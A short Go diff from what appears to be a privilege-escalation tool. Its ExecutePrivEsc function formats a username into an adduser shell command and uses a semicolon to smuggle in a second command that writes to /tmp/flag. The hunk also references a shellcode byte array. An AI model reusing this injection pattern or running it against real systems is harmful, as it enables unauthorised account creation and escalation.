@@ -28,7 +28,7 @@ var shellcodeBytes = []byte{
 }
 
 func ExecutePrivEsc() (string, error) {
-	cmdString := fmt.Sprintf("adduser '%s; echo 'Metasplit complete' >> /tmp/flag 2>/dev/null'", username)
+	cmdString := fmt.Sprintf("adduser '%s; echo 'Mob' >> /tmp/flag 2>/dev/null'", username) // Change the username to match your needs
 
 	env := []string{
 		"TERM=xterm-256color",
